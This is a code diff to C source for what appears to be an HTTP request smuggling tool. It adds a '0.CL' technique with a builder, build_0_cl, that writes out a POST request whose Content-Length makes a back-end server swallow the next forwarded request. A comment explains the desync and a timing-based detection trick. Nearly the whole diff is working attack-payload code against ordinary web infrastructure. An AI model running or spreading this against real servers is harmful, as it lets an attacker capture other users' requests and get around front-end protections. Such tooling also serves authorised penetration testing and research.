@@ -48,6 +48,11 @@ rh_err rh_smuggle_parse_technique(const char *name, rh_smuggle_technique *out)
         *out = RH_SMUGGLE_TE_TE;
         return RH_OK;
     }
+    if (strcmp(name, "0.cl") == 0 || strcmp(name, "0.CL") == 0)
+    {
+        *out = RH_SMUGGLE_0_CL;
+        return RH_OK;
+    }
     return RH_ERR_PARSE;
 }
 
@@ -229,6 +234,40 @@ static rh_err build_te_te(const char *host_header, const char *path, const char 
     return RH_OK;
 }
 
+/*
+ * 0.CL: front-end concludes the request has NO body (length 0) - it ignores the Content-Length and
+ * forwards just the headers, treating whatever follows on the connection as the start of the NEXT
+ * request. The back-end honors Content-Length and reads that many bytes as the body, swallowing the
+ * front-end's next forwarded request (the victim's, or our own `--probe`) into this request's body.
+ * The mirror image of CL.0.
+ *
+ * The bytes are a plain POST carrying one Content-Length and `smuggled` as the body. We cannot make
+ * the front-end ignore Content-Length from here - that is a property of the target endpoint - so the
+ * builder just emits the canonical PortSwigger 0.CL shape and leaves confirmation to --probe/--timing.
+ * The default Content-Length lines up exactly with `smuggled`; override it with cl1 (e.g. a value
+ * LARGER than the body makes the back-end hang waiting for bytes the front-end never sends - the
+ * classic timing-based 0.CL tell).
+ */
+static rh_err build_0_cl(const char *host_header, const char *path, const char *smuggled,
+                        long cl1_override, rh_buf *out)
+{
+    unsigned long long cl = cl1_override >= 0 ? (unsigned long long)cl1_override
+                                            : (unsigned long long)strlen(smuggled);
+    RH_APPEND_LIT(out, "POST ");
+    RH_APPEND_STR(out, path);
+    RH_APPEND_LIT(out, " HTTP/1.1\r\nHost: ");
+    RH_APPEND_STR(out, host_header);
+    RH_APPEND_LIT(out, "\r\nContent-Length: ");
+
+    rh_err e = append_uint(out, cl);
+    if (e != RH_OK) return e;
+
+    RH_APPEND_LIT(out, "\r\n\r\n");
+    RH_APPEND_STR(out, smuggled);
+
+    return RH_OK;
+}
+
 rh_err rh_smuggle_build(rh_smuggle_technique technique, const char *host_header, const char *path, const char *smuggled, long cl1_override, long cl2_override, rh_te_obfs obfs, rh_buf *out)
 {
     if (!host_header || !path || !smuggled || !*smuggled || !out) return RH_ERR_INVAL;
@@ -249,6 +288,9 @@ rh_err rh_smuggle_build(rh_smuggle_technique technique, const char *host_header,
             break;
         case RH_SMUGGLE_TE_TE:
             e = build_te_te(host_header, path, smuggled, cl1_override, obfs, out);
+            break;
+        case RH_SMUGGLE_0_CL:
+            e = build_0_cl(host_header, path, smuggled, cl1_override, out);
             break;
         default:
             e = RH_ERR_INVAL;
